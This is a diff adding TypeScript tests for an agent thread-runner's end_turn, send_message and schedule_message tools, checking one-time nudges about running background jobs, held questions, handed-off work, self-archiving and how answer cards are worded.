+  const { call } = tools(h, thread.id, undefined, () => true);
+  const away = { needs: 'nothing', snooze: '6h' };
+  toolCall(s, 'e1', END_TURN, away);
+  const refused = await call('end_turn', away);
+  assert.equal(refused.error, true);
+  s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e1', ok: false, text: refused.text, truncated: false, images: [] } });
+  s.text('m2', "I'll let them finish.");
+  s.result('completed');
+  await tick();
+  const sum = h.runner.get(thread.id);
+  assert.equal(sum.snoozedUntil, undefined);
+  assert.equal(sum.archivedAt, undefined);
+  assert.equal(s.killed, false, 'the CLI and its sub-agent are still there');
+});
+
+test('a refusal after an accepted snooze takes that snooze back too', async () => {
+  // Codex and Gemini's third review: the refused repeat restored the call
+  // before it, snooze and all, and stopping there killed the new work.
+  const h = makeHarness();
+  const { thread, s } = start(h);
+  s.text('m1', 'Done for now.');
+  const { call } = tools(h, thread.id, undefined, () => true);
+  const away = { needs: 'nothing', snooze: '6h' };
+  toolCall(s, 'e1', END_TURN, away);
+  const taken = await call('end_turn', away);
+  assert.equal(taken.error, false, taken.text);
+  s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e1', ok: true, text: taken.text, truncated: false, images: [] } });
+  s.out({ kind: 'tasks', tasks: [{ id: 'a1', type: 'local_agent', kind: 'agent', description: 'Fix the picker' }] });
+  toolCall(s, 'e2', END_TURN, away);
+  const refused = await call('end_turn', away);
+  assert.equal(refused.error, true);
+  s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e2', ok: false, text: refused.text, truncated: false, images: [] } });
+  s.result('completed');
+  await tick();
+  assert.equal(h.runner.get(thread.id).snoozedUntil, undefined);
+  assert.equal(s.killed, false);
+});
+
+test('the older end_turn form refuses once to snooze with its own work running', async () => {
+  const h = makeHarness();
+  const { thread, s } = start(h);
+  s.text('m1', 'Fixes are underway.');
+  s.out({ kind: 'tasks', tasks: [{ id: 'a1', type: 'local_agent', kind: 'agent', description: 'Fix the picker' }] });
+  const { call } = tools(h, thread.id);
+  const away = { needs: 'nothing', snooze: '6h', summary: ['Started the fixes.'] };
+  toolCall(s, 'e1', END_TURN, away);
+  const refused = await call('end_turn', away);
+  assert.equal(refused.error, true, refused.text);
+  assert.match(refused.text, /^Not ended: putting this thread away would stop your background work still running \("Fix the picker"\)/);
+  s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e1', ok: false, text: refused.text, truncated: false, images: [] } });
+  toolCall(s, 'e2', END_TURN, away);
+  assert.doesNotMatch((await call('end_turn', away)).text, /putting this thread away/);
+});
+
+test('held asks: the next turn is asked once before ending with nothing, and a job started later holds nothing', async () => {
+  // Codex and Gemini's review, 24 Nov: the turn the landing's end opens
+  // said "Landed", needs nothing, and the held card was gone unseen.
+  const ask = { asks: [{ question: 'Pass on the Terminal tabs PR?', options: [{ label: 'Pass', does: 'I leave the PR alone' }, { label: 'Take it', does: 'I work on the PR' }] }], askWhen: 'jobsEnd' };
+  const h = makeHarness();
+  const { thread, s } = start(h);
+  s.text('m1', 'Landing now.');
+  s.out({ kind: 'tasks', tasks: [{ id: 'b1', type: 'local_bash', kind: 'shell', description: 'Land the picker fix' }] });
+  const { call } = tools(h, thread.id, undefined, () => true);
+  toolCall(s, 'e1', END_TURN, ask);
+  assert.equal((await call('end_turn', ask)).error, false);
+  s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e1', ok: true, text: 'Noted: this thread needs the user.', truncated: false, images: [] } });
+  s.result('completed');
+  assert.equal(h.runner.get(thread.id).waitState, 'job');
+  // The landing goes and a dev server is left: it isn't what the asks wait for.
+  s.out({ kind: 'tasks', tasks: [{ id: 'b2', type: 'local_bash', kind: 'shell', description: 'Dev server' }] });
+  assert.equal(h.runner.get(thread.id).waitState, 'job', 'held through the wake grace');
+  h.clock.advance(60_000);
+  assert.equal(h.runner.get(thread.id).asksAfterJobs, undefined);
+  assert.equal(h.runner.get(thread.id).waitState, 'needsYou');
+  // A turn that ends with no end_turn at all leaves the held card standing.
+  h.runner.send(thread.id, 'next');
+  await tick();
+  const s2 = h.adapter.last;
+  s2.text('m2', 'Landed.');
+  s2.result('completed');
+  const sum = h.runner.get(thread.id);
+  assert.equal(sum.needs, 'you');
+  assert.equal(sum.asks?.[0].action, 'Pass on the Terminal tabs PR?');
+  // And one can't end with nothing without hearing about them, once.
+  h.runner.send(thread.id, 'and now?');
+  await tick();
+  const s3 = h.adapter.last;
+  s3.text('m3', 'All landed.');
+  const done = { needs: 'nothing' };
+  toolCall(s3, 'e2', END_TURN, done);
+  const refused = await call('end_turn', done);
+  assert.equal(refused.error, true);
+  assert.match(refused.text, /^Not ended: last turn you held asks back until your job ended, and the user has not seen them \("Pass on the Terminal tabs PR\?"\)/);
+  s3.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e2', ok: false, text: refused.text, truncated: false, images: [] } });
+  toolCall(s3, 'e3', END_TURN, done);
+  assert.equal((await call('end_turn', done)).error, false);
+});
+
+test('end_turn with asks and a shell job running: "now" is taken at once and goes to the Inbox, and with no job nothing is asked', async () => {
+  const ask = { asks: [{ question: 'Does the preview look right?', options: [{ label: 'Yes', does: 'I proceed' }, { label: 'No', does: 'I stop here' }] }] };
+  const h = makeHarness();
+  const { thread, s } = start(h);
+  s.text('m1', 'The preview is up.');
+  s.out({ kind: 'tasks', tasks: [{ id: 'b1', type: 'local_bash', kind: 'shell', description: 'Dev server' }] });
+  const { call } = tools(h, thread.id, undefined, () => true);
+  const now = { ...ask, askWhen: 'now' };
+  toolCall(s, 'e1', END_TURN, now);
+  assert.equal((await call('end_turn', now)).error, false);
+  s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e1', ok: true, text: 'Noted: this thread needs the user.', truncated: false, images: [] } });
+  s.result('completed');
+  const sum = h.runner.get(thread.id);
+  assert.equal(sum.asksAfterJobs, undefined);
+  assert.equal(sum.waitState, 'needsYou');
+
+  const other = makeHarness();
+  const o = start(other);
+  o.s.text('m1', 'Done.');
+  const plain = tools(other, o.thread.id, undefined, () => true);
+  toolCall(o.s, 'e1', END_TURN, ask);
+  assert.equal((await plain.call('end_turn', ask)).error, false);
+});
+
 test('end_turn asks once about an ask pointing at another thread with no link, and takes a thread: link', async () => {
   // 17 Nov 2026: "Pick a direction ... in its own thread", no answers, no
   // link, and on the phone no way to that thread.
-  const deadEnd = { asks: [{ question: 'Is it lit?', options: [{ label: 'Yes' }, { label: 'No' }] }, { question: 'Pick a direction for the app in its own thread.' }] };
+  const deadEnd = { asks: [{ question: 'Is it lit?', options: [{ label: 'Yes', does: 'I proceed' }, { label: 'No', does: 'I stop here' }] }, { question: 'Pick a direction for the app in its own thread.' }] };
   const h = makeHarness();
   const { thread, s } = start(h);
   s.text('m1', 'Checked the lights.');
@@ -1297,6 +1813,250 @@ test('end_turn asks once about an ask pointing at another thread with no link, a
   assert.deepEqual(toPhoneAsk({ action: 'x', links: [{ title: 'Open its thread', url: `thread:${app.id}` }, { title: 'File', url: '/tmp/a.png' }] }).links, [{ title: 'Open its thread', url: `thread:${app.id}` }]);
 });
 
+test('end_turn asks once when a thread another started passed its work to a thread still open (b54f1d46, 4 Dec)', async () => {
+  // The Omi sweep sent its bugs and cost numbers to the thread moving
+  // Earshot onto Modal, then asked Mike that thread's question itself.
+  const card = { headline: 'MOSS day 1', asks: [{ question: 'Keep the capitals the new model writes?', options: [{ label: 'Keep them', does: 'I leave the capitals in' }, { label: 'Go lowercase', does: 'I use lowercase' }] }] };
+  const setup = (startedByCoordinator = true) => {
+    const h = makeHarness();
+    const owner = start(h, 'Move Earshot to Modal');
+    const coord = start(h, 'Omi coordinator');
+    const sweep = start(h, 'Daily Omi sweep', startedByCoordinator ? { startedBy: { kind: 'thread', label: 'Coordinator', threadId: coord.thread.id } } : {});
+    sweep.s.text('m1', 'Checked the first clips.');
+    return { h, owner, coord, sweep, call: tools(h, sweep.thread.id, undefined, () => true).call };
+  };
+  const end = async (t: ReturnType<typeof setup>, itemId: string, args: Record<string, unknown>) => {
+    toolCall(t.sweep.s, itemId, END_TURN, args);
+    const r = await t.call('end_turn', args);
+    t.sweep.s.out({ kind: 'event', event: { type: 'tool.result', itemId, ok: !r.error, text: r.text, truncated: false, images: [] } });
+    return r;
+  };
+
+  const t = setup();
+  assert.equal((await t.call('send_message', { threadId: t.owner.thread.id, text: 'A "(pause)" loop reached Earshot.' })).error, false);
+  const refused = await end(t, 'e1', card);
+  assert.equal(refused.error, true);
+  assert.ok(refused.text.startsWith(HANDOFF_NUDGE), refused.text);
+  assert.match(refused.text, new RegExp(`thread:${t.owner.thread.id}`));
+  assert.match(refused.text, /archive: true/);
+  // Once a turn: as it was, it's taken.
+  assert.equal((await end(t, 'e2', card)).error, false);
+  // The next turn, which sent nothing, isn't asked about the last one's.
+  t.sweep.s.result();
+  await tick();
+  t.h.runner.send(t.sweep.thread.id, 'Anything else?');
+  await tick();
+  const next = { ...t, sweep: { ...t.sweep, s: t.h.adapter.last } };
+  next.sweep.s.init();
+  next.sweep.s.text('m2', 'Nothing else.');
+  assert.equal((await end(next, 'e3', card)).error, false);
+
+  // Archiving itself is what it asks for.
+  const archiving = setup();
+  await archiving.call('send_message', { threadId: archiving.owner.thread.id, text: 'Yours now.' });
+  assert.equal((await end(archiving, 'e1', { headline: 'Passed on', needs: 'nothing', archive: true })).error, false);
+
+  // A report to its own starter, or a thread Mike started, isn't asked about.
+  const toStarter = setup();
+  await toStarter.call('send_message', { threadId: toStarter.coord.thread.id, text: 'Sweep done.' });
+  assert.equal((await end(toStarter, 'e1', card)).error, false);
+  const mikes = setup(false);
+  await mikes.call('send_message', { threadId: mikes.owner.thread.id, text: 'Yours now.' });
+  assert.equal((await end(mikes, 'e1', card)).error, false);
+
+  // Nor one sent to a thread that's archived since.
+  const gone = setup();
+  await gone.call('send_message', { threadId: gone.owner.thread.id, text: 'Yours now.' });
+  gone.owner.s.result();
+  await tick();
+  gone.h.runner.update({ threadId: gone.owner.thread.id, archived: true });
+  assert.equal((await end(gone, 'e1', card)).error, false);
+});
+
+test('end_turn asks once when Mike pointed the turn at a thread still waiting on him (456da79f, 3 Dec)', async () => {
+  // Mike asked "Is this thread related?" with a link to a Sentry thread
+  // still asking him about runner freezes; the thread fixed them, said so
+  // and ended, and the Sentry thread kept asking until he went there.
+  const h = makeHarness();
+  const sentry = start(h, 'Sentry: runner freezes');
+  const ask = { asks: [{ question: 'Record a profile when the runner freezes?', options: [{ label: 'Yes', does: 'I proceed' }, { label: 'Leave it', does: 'I leave it alone' }] }] };
+  toolCall(sentry.s, 'e1', END_TURN, ask);
+  sentry.s.result();
+  await tick();
+  assert.equal(h.runner.get(sentry.thread.id).needs, 'you');
+  const done = start(h, 'Ship the docs');
+  done.s.result();
+  await tick();
+
+  const mine = start(h, `Something locked up. Is this thread related? [Sentry: runner freezes](thread:${sentry.thread.id}) Also [docs](thread:${done.thread.id})`);
+  mine.s.text('m1', 'Same freeze, fixed and landed.');
+  const { call } = tools(h, mine.thread.id, undefined, () => true);
+  const card = { headline: 'Freezes fixed', needs: 'nothing' };
+  toolCall(mine.s, 'e1', END_TURN, card);
+  const refused = await call('end_turn', card);
+  assert.equal(refused.error, true);
+  assert.ok(refused.text.startsWith(SETTLED_ELSEWHERE_NUDGE), refused.text);
+  assert.match(refused.text, new RegExp(`thread:${sentry.thread.id}`));
+  assert.doesNotMatch(refused.text, new RegExp(done.thread.id), 'one with nothing waiting on Mike is left out');
+  mine.s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e1', ok: false, text: refused.text, truncated: false, images: [] } });
+  toolCall(mine.s, 'e2', END_TURN, card);
+  assert.equal((await call('end_turn', card)).error, false);
+
+  // Told with send_message this turn, it isn't asked about.
+  const again = start(h, `Is this related? [Sentry](thread:${sentry.thread.id})`);
+  again.s.text('m1', 'Yes, fixed.');
+  const t2 = tools(h, again.thread.id, undefined, () => true);
+  await t2.call('send_message', { threadId: sentry.thread.id, text: 'Fixed in 8336117de; you can archive yourself.' });
+  toolCall(again.s, 'e1', END_TURN, card);
+  assert.equal((await t2.call('end_turn', card)).error, false);
+  // Passed on and pointed at both: one note, then it's taken.
+  const coord = start(h, 'Coordinator');
+  const both = start(h, `Sweep, and see [Sentry](thread:${sentry.thread.id})`, { startedBy: { kind: 'thread', label: 'Coordinator', threadId: coord.thread.id } });
+  both.s.text('m1', 'Swept.');
+  const t3 = tools(h, both.thread.id, undefined, () => true);
+  await t3.call('send_message', { threadId: done.thread.id, text: 'Yours.' });
+  toolCall(both.s, 'e1', END_TURN, card);
+  const once = await t3.call('end_turn', card);
+  assert.equal(once.error, true);
+  both.s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e1', ok: false, text: once.text, truncated: false, images: [] } });
+  toolCall(both.s, 'e2', END_TURN, card);
+  assert.equal((await t3.call('end_turn', card)).error, false);
+  // A link in another agent's message isn't Mike pointing at it.
+  assert.deepEqual(threadsMikeLinked([{ seq: 1, ts: '', threadId: 'x', type: 'user.message', text: `[Sent by the agent in the thread "A" (1234abcd)]\n\n[S](thread:${sentry.thread.id})`, images: [] }]), []);
+});
+
+test('a thread told by another that its work is done is asked once to archive itself, never over an unread answer (456da79f, 5 Dec)', async () => {
+  // a3c171b9 told the Sentry thread its runner freezes were fixed in
+  // 8336117de; it still ended as a Done card Mike had to archive.
+  const setup = async (seen: boolean) => {
+    const h = makeHarness();
+    const sentry = start(h, 'Sentry: runner freezes');
+    sentry.s.text('m1', 'Looks like a freeze in the runner.');
+    toolCall(sentry.s, 'e1', END_TURN, { asks: [{ question: 'Record a profile when it freezes?', options: [{ label: 'Yes', does: 'I proceed' }, { label: 'Leave it', does: 'I leave it alone' }] }] });
+    sentry.s.result();
+    await tick();
+    if (seen) h.runner.markSeen(sentry.thread.id, h.runner.get(sentry.thread.id).lastSeq);
+    const fixer = start(h, 'Fix the freezes');
+    fixer.s.text('m1', 'Fixed.');
+    const sent = await tools(h, fixer.thread.id).call('send_message', { threadId: sentry.thread.id, text: 'Fixed in 8336117de, so you can archive yourself.' });
+    assert.equal(sent.error, false, sent.text);
+    await tick();
+    // Its own session carries on, or a fresh one if that one ended.
+    const s = h.adapter.last === fixer.s ? sentry.s : h.adapter.last;
+    if (s !== sentry.s) s.init();
+    s.text('m2', 'Settled by 8336117de.');
+    const { call } = tools(h, sentry.thread.id);
+    let n = 0;
+    const end = async (args: Record<string, unknown>) => {
+      const itemId = `t${++n}`;
+      toolCall(s, itemId, END_TURN, args);
+      const r = await call('end_turn', args);
+      s.out({ kind: 'event', event: { type: 'tool.result', itemId, ok: !r.error, text: r.text, truncated: false, images: [] } });
+      return r;
+    };
+    return { h, sentry, fixer, s, end };
+  };
+  const done = { headline: 'Fixed elsewhere', needs: 'nothing' };
+
+  const t = await setup(true);
+  const asked = await t.end(done);
+  assert.equal(asked.error, true);
+  assert.ok(asked.text.startsWith(SETTLED_HERE_NUDGE), asked.text);
+  assert.match(asked.text, new RegExp(`thread:${t.fixer.thread.id.slice(0, 8)}`));
+  assert.equal((await t.end({ ...done, archive: true })).error, false);
+  t.s.result();
+  await tick();
+  assert.ok(t.h.runner.get(t.sentry.thread.id).archivedAt, 'archived itself');
+
+  // Once a turn: as it was, it's taken, and stays a Done card.
+  const asIs = await setup(true);
+  assert.equal((await asIs.end(done)).error, true);
+  assert.equal((await asIs.end(done)).error, false);
+
+  // Mike hasn't read its answer to him: not asked, and an archive is
+  // refused, and kept by the runner if it got through anyway.
+  const unread = await setup(false);
+  assert.equal((await unread.end({ ...done, archive: true })).text, KEEPS_ANSWER);
+  assert.equal((await unread.end(done)).error, false, 'no note when it may not archive');
+  // Nor while it waits on something.
+  const waiting = await setup(true);
+  assert.equal((await waiting.end({ ...done, waitForRuns: true })).error, false);
+  // A refused call that stands anyway puts it away by no other means.
+  const kept = await setup(false);
+  toolCall(kept.s, 'x1', END_TURN, { ...done, archive: true, snooze: '2h' });
+  toolResult(kept.s, 'x1');
+  kept.s.result();
+  await tick();
+  assert.equal(kept.h.runner.get(kept.sentry.thread.id).archivedAt, undefined);
+  assert.equal(kept.h.runner.get(kept.sentry.thread.id).snoozedUntil, undefined);
+  const notes = (await kept.h.runner.events(kept.sentry.thread.id, {})).events.filter((e) => e.type === 'system.note').map((e) => (e as { text: string }).text);
+  assert.ok(notes.some((x) => x.startsWith('Kept in the inbox, not archived')), notes.join('\n'));
+
+  // A report from a thread it started isn't news of its own work, nor is
+  // the brief a thread was started with, or a report from another Mac.
+  assert.match(farReportText({ title: 'T', threadId: 'abcdef12-0000-0000-0000-000000000000', runnerName: 'bruce', reply: 'Done.' }), FAR_REPORT);
+  assert.doesNotMatch('[Sent by the agent in the thread "T" (abcdef12)]\n\nFrom bruce, it landed.', FAR_REPORT);
+  const h = makeHarness();
+  const parent = start(h, 'Sweep the logs');
+  parent.s.text('m1', 'Started a helper.');
+  const child = start(h, `[Sent by the agent in the thread "Sweep the logs" (${parent.thread.id.slice(0, 8)})]\n\nLook at one log`, { startedBy: { kind: 'thread', label: 'Sweep the logs', threadId: parent.thread.id } });
+  toolCall(parent.s, 'p1', END_TURN, done);
+  toolResult(parent.s, 'p1');
+  parent.s.result();
+  await tick();
+  h.runner.markSeen(parent.thread.id, h.runner.get(parent.thread.id).lastSeq);
+  child.s.text('m1', 'Looked.');
+  toolCall(child.s, 'c1', END_TURN, done);
+  assert.equal((await tools(h, child.thread.id).call('end_turn', done)).error, false, 'its brief is no news');
+  assert.equal((await tools(h, child.thread.id).call('send_message', { threadId: parent.thread.id, text: 'Nothing in it.' })).error, false);
+  child.s.result();
+  await tick();
+  const s = h.adapter.last === child.s ? parent.s : h.adapter.last;
+  if (s !== parent.s) s.init();
+  assert.ok((await h.runner.events(parent.thread.id, {})).events.some((e) => e.type === 'user.message' && e.text.includes('Nothing in it.')), 'the report reached it');
+  s.text('m2', 'Noted.');
+  toolCall(s, 'p2', END_TURN, done);
+  assert.equal((await tools(h, parent.thread.id).call('end_turn', done)).error, false);
+});
+
+test('schedule_message asks once before a one-off check in a new thread (1de0b9db, 4 Dec)', async () => {
+  // 20fcb4ca booked "24h Modal spend check" as a new thread while it was
+  // still on the same costs; it ran as a thread of its own in Mike's inbox.
+  const scheduling = (h: ReturnType<typeof makeHarness>, id: string) => {
+    const sched = new Scheduler({ runner: h.runner, home: h.home, clock: h.clock, log: nullLogger, zone: () => 'UTC' });
+    sched.start();
+    const t = buildThreadbearTools(h.runner, id, () => h.clock.now(), sched, undefined, undefined, { sleep: async () => undefined }).find((x) => x.name === 'schedule_message')!;
+    return async (args: Record<string, unknown>) => {
+      const r = (await t.handler(args as never, {})) as { content: { text: string }[]; isError?: boolean };
+      return { text: r.content.map((c) => c.text).join('\n'), error: Boolean(r.isError) };
+    };
+  };
+  const h = makeHarness();
+  const { thread, s } = start(h, 'Move Earshot to Modal');
+  s.text('m1', 'Batching is live.');
+  const call = scheduling(h, thread.id);
+  const check = { title: '24h Modal spend check', text: 'Check Modal spend after a day.', when: '1d', new_thread: true };
+  // A bad time is said first, and doesn't spend the note.
+  assert.doesNotMatch((await call({ ...check, when: 'whenever' })).text, /^Not scheduled/);
+  const refused = await call(check);
+  assert.equal(refused.error, true);
+  assert.ok(refused.text.startsWith(SCHEDULE_HERE_NUDGE), refused.text);
+  assert.match(refused.text, /leave out new_thread/);
+  s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'x1', ok: false, text: refused.text, truncated: false, images: [] } });
+  // Once a turn: as it was, it's booked.
+  const booked = await call(check);
+  assert.equal(booked.error, false, booked.text);
+  assert.match(booked.text, /^Scheduled /);
+  // Sent here it never is; nor is one repeating or starred.
+  const h2 = makeHarness();
+  const o = start(h2);
+  const call2 = scheduling(h2, o.thread.id);
+  for (const args of [{ when: '1d' }, { cron: '@daily', new_thread: true }, { when: '1d', new_thread: true, star: true }]) {
+    const r = await call2({ text: 'x', ...args });
+    assert.equal(r.error, false, r.text);
+  }
+});
+
 test("an ask's review link reaches the phone, which opens it in its Reviews sheet", () => {
   // 21 Nov 2026: a pick between three mocks reached the phone as a bare
   // question, its "Open the three mocks" link dropped on the way.
@@ -1307,8 +2067,8 @@ test("an ask's review link reaches the phone, which opens it in its Reviews shee
 
 test('end_turn asks once for a try at a step a card hands over, in both forms', async () => {
   const forms = [
-    { oneReply: true, offering: { asks: [{ question: 'Turn on the setting.', options: [{ label: 'Done' }, { label: 'Can you do it?' }] }] }, plain: { asks: [{ question: 'Should I sign you up for the store?', options: [{ label: 'Sign me up' }, { label: 'Hold off' }] }] } },
-    { oneReply: false, offering: { summary: ['Built it.'], asks: [{ action: 'Turn on the setting.', why: 'It stops it quitting.', options: ['Done', 'Can you do it?'] }] }, plain: { summary: ['Built it.'], asks: [{ action: 'Should I sign you up for the store?', why: 'It costs $5.', options: ['Sign me up', 'Hold off'] }] } },
+    { oneReply: true, offering: { asks: [{ question: 'Turn on the setting.', options: [{ label: 'Done', does: 'I continue from here' }, { label: 'Can you do it?', does: 'I try the step myself' }] }] }, plain: { asks: [{ question: 'Should I sign you up for the store?', options: [{ label: 'Sign me up', does: 'I register you' }, { label: 'Hold off', does: 'I wait' }] }] } },
+    { oneReply: false, offering: { summary: ['Built it.'], asks: [{ action: 'Turn on the setting.', why: 'It stops it quitting.', options: [{ label: 'Done', does: 'I continue from here' }, { label: 'Can you do it?', does: 'I try the step myself' }] }] }, plain: { summary: ['Built it.'], asks: [{ action: 'Should I sign you up for the store?', why: 'It costs $5.', options: [{ label: 'Sign me up', does: 'I register you' }, { label: 'Hold off', does: 'I wait' }] }] } },
   ];
   for (const { oneReply, offering, plain } of forms) {
     const h = makeHarness();
@@ -1343,8 +2103,8 @@ test('end_turn asks once for a try at a step a card hands over, in both forms', 
 // The plain-card note (needs.ts, plainCardNudge): on by default, once a turn.
 test('end_turn asks once for a card with answers to be read as the user will, in both forms', async () => {
   const forms = [
-    { oneReply: true, card: { asks: [{ question: "Which design for Let's Build It's Apple subscriptions?", options: [{ label: 'B: thin machine' }, { label: 'C: no machine' }] }] }, step: { asks: [{ question: 'Is the Hetzner box still worth keeping?' }] } },
-    { oneReply: false, card: { summary: ['Assessed it.'], asks: [{ action: 'Which design?', why: 'Three ways to go.', options: ['B: thin machine', 'C: no machine'] }] }, step: { summary: ['Built it.'], asks: [{ action: 'Is the Hetzner box still worth keeping?', why: 'It costs $5 a month.' }] } },
+    { oneReply: true, card: { asks: [{ question: "Which design for Let's Build It's Apple subscriptions?", options: [{ label: 'B: thin machine', does: 'I use a small state machine' }, { label: 'C: no machine', does: 'I omit the state machine' }] }] }, step: { asks: [{ question: 'Is the Hetzner box still worth keeping?' }] } },
+    { oneReply: false, card: { summary: ['Assessed it.'], asks: [{ action: 'Which design?', why: 'Three ways to go.', options: [{ label: 'B: thin machine', does: 'I use a small state machine' }, { label: 'C: no machine', does: 'I omit the state machine' }] }] }, step: { summary: ['Built it.'], asks: [{ action: 'Is the Hetzner box still worth keeping?', why: 'It costs $5 a month.' }] } },
   ];
   const endTurnOf = (h: ReturnType<typeof makeHarness>, id: string, oneReply: boolean) => {
     const t = buildThreadbearTools(h.runner, id, Date.now, undefined, undefined, undefined, { oneReply: () => oneReply, sleep: async () => undefined }).find((x) => x.name === 'end_turn')!;
@@ -1375,7 +2135,162 @@ test('end_turn asks once for a card with answers to be read as the user will, in
     toolCall(o.s, 'e1', END_TURN, step);
     const fine = await endTurnOf(other, o.thread.id, oneReply)(step);
     assert.equal(fine.error, false, fine.text);
+
+    // A card that links a show_options review is still skipped.
+    const rev = makeHarness();
+    const r = start(rev);
+    r.s.text('m1', 'Two mockups ready.');
+    const reviewCard = oneReply
+      ? { asks: [{ question: 'Which layout?', options: [{ label: 'A', does: 'I build the first layout' }, { label: 'B', does: 'I build the second layout' }], links: [{ title: 'Compare them', url: 'review:abc-123' }] }] }
+      : { summary: ['Two mockups ready.'], asks: [{ action: 'Which layout?', why: 'Compare them.', options: [{ label: 'A', does: 'I build the first layout' }, { label: 'B', does: 'I build the second layout' }], links: [{ title: 'Compare them', url: 'review:abc-123' }] }] };
+    toolCall(r.s, 'e1', END_TURN, reviewCard);
+    const revOk = await endTurnOf(rev, r.thread.id, oneReply)(reviewCard);
+    assert.equal(revOk.error, false, revOk.text);
   }
+});
+
+// The two-checks note (needs.ts, picksFromSeveral): the plain-card note's
+// place, for a card with three or more answers.
+test('end_turn asks a card with three answers for worked examples first, then plain words', async () => {
+  const h = makeHarness();
+  const { thread, s } = start(h);
+  s.text('m1', 'Three ways it could go.');
+  const t = buildThreadbearTools(h.runner, thread.id, Date.now, undefined, undefined, undefined, { oneReply: () => true, sleep: async () => undefined }).find((x) => x.name === 'end_turn')!;
+  const endTurn = async (args: Record<string, unknown>) => {
+    const r = (await t.handler(args as never, {})) as { content: { text: string }[]; isError?: boolean };
+    return { text: r.content.map((c) => c.text).join('\n'), error: Boolean(r.isError) };
+  };
+  const card = { asks: [{ question: 'When an email arrives for an open thread, how should its agent handle it?', options: [{ label: 'Start, careful mode', does: 'Ask before edits' }, { label: 'Wait for my tap', does: 'Leave the email until I tap' }, { label: 'Start, full access', does: 'Start work immediately' }] }] };
+  toolCall(s, 'e1', END_TURN, card);
+  const refused = await endTurn(card);
+  assert.equal(refused.error, true);
+  assert.ok(refused.text.startsWith(PLAIN_CARD_NUDGE), refused.text);
+  assert.match(refused.text, /worked example/);
+  s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e1', ok: false, text: refused.text, truncated: false, images: [] } });
+  toolCall(s, 'e2', END_TURN, card);
+  const taken = await endTurn(card);
+  assert.equal(taken.error, false, taken.text);
+});
+
+// The sketch-first note (needs.ts, defersPicture): the same once-a-turn card
+// note, in other words, for a card that offers the picture after the pick.
+test('end_turn asks once for the picture before the pick, and that is the turn\'s one card note', async () => {
+  const h = makeHarness();
+  const { thread, s } = start(h);
+  s.text('m1', 'Four ways the menu could work.');
+  const t = buildThreadbearTools(h.runner, thread.id, Date.now, undefined, undefined, undefined, { oneReply: () => true, sleep: async () => undefined }).find((x) => x.name === 'end_turn')!;
+  const endTurn = async (args: Record<string, unknown>) => {
+    const r = (await t.handler(args as never, {})) as { content: { text: string }[]; isError?: boolean };
+    return { text: r.content.map((c) => c.text).join('\n'), error: Boolean(r.isError) };
+  };
+  const card = { asks: [{ question: 'Hibernate menu: how should "or wake when my inbox empties" fit in, so I can mock it up?', options: [{ label: 'Tick box at bottom', does: 'Add a checkbox' }, { label: 'Hold Option key', does: 'Show it with Option held' }] }] };
+  toolCall(s, 'e1', END_TURN, card);
+  const refused = await endTurn(card);
+  assert.equal(refused.error, true);
+  assert.ok(refused.text.startsWith(PLAIN_CARD_NUDGE), refused.text);
+  assert.match(refused.text, /Show first/);
+  s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e1', ok: false, text: refused.text, truncated: false, images: [] } });
+  // Called again as it was, it stands: no plain-card note on top.
+  toolCall(s, 'e2', END_TURN, card);
+  const taken = await endTurn(card);
+  assert.equal(taken.error, false, taken.text);
+});
+
+test('end_turn asks once for done-card next rows to be read as the user will, in both forms', async () => {
+  const forms = [
+    {
+      oneReply: true,
+      withNext: { headline: 'Checked the card', needs: 'nothing', next: ['Draft a Slack message to David Winer to move Convex evals off my Ramp card'] },
+      emptyNext: { headline: 'All done', needs: 'nothing', next: [] },
+      blankNext: { headline: 'All done', needs: 'nothing', next: ['   '] },
+      noNext: { headline: 'All done', needs: 'nothing' },
+    },
+    {
+      oneReply: false,
+      withNext: { summary: ['Checked the card.'], needs: 'nothing', next: ['Draft a Slack message to David Winer to move Convex evals off my Ramp card'] },
+      emptyNext: { summary: ['All done.'], needs: 'nothing', next: [] },
+      blankNext: { summary: ['All done.'], needs: 'nothing', next: ['   '] },
+      noNext: { summary: ['All done.'], needs: 'nothing' },
+    },
+  ];
+  const endTurnOf = (h: ReturnType<typeof makeHarness>, id: string, oneReply: boolean, plainCardNote?: boolean) => {
+    const t = buildThreadbearTools(h.runner, id, Date.now, undefined, undefined, undefined, { oneReply: () => oneReply, plainCardNote, sleep: async () => undefined }).find((x) => x.name === 'end_turn')!;
+    return async (args: Record<string, unknown>) => {
+      const r = (await t.handler(args as never, {})) as { content: { text: string }[]; isError?: boolean };
+      return { text: r.content.map((c) => c.text).join('\n'), error: Boolean(r.isError) };
+    };
+  };
+  for (const { oneReply, withNext, emptyNext, blankNext, noNext } of forms) {
+    const h = makeHarness();
+    const { thread, s } = start(h);
+    s.text('m1', 'Checked the billing setup.');
+    const endTurn = endTurnOf(h, thread.id, oneReply);
+    toolCall(s, 'e1', END_TURN, withNext);
+    const refused = await endTurn(withNext);
+    assert.equal(refused.error, true);
+    assert.ok(refused.text.startsWith(PLAIN_CARD_NUDGE), refused.text);
+    assert.match(refused.text, /follow-up rows/);
+    s.out({ kind: 'event', event: { type: 'tool.result', itemId: 'e1', ok: false, text: refused.text, truncated: false, images: [] } });
+    // Once a turn: called again as it was (or reworded), the done card stands.
+    toolCall(s, 'e2', END_TURN, withNext);
+    const taken = await endTurn(withNext);
+    assert.equal(taken.error, false, taken.text);
+
+    // Empty, whitespace-only, or omitted `next` rows never trigger the nudge.
+    for (const plain of [emptyNext, blankNext, noNext]) {
+      const other = makeHarness();
+      const o = start(other);
+      o.s.text('m1', 'Done.');
+      toolCall(o.s, 'e1', END_TURN, plain);
+      const fine = await endTurnOf(other, o.thread.id, oneReply)(plain);
+      assert.equal(fine.error, false, fine.text);
+    }
+
+    // plainCardNote: false suppresses the next-row nudge too.
+    const off = makeHarness();
+    const f = start(off);
+    f.s.text('m1', 'Done.');
+    toolCall(f.s, 'e1', END_TURN, withNext);
+    const quiet = await endTurnOf(off, f.thread.id, oneReply, false)(withNext);
+    assert.equal(quiet.error, false, quiet.text);
+  }
+});
+
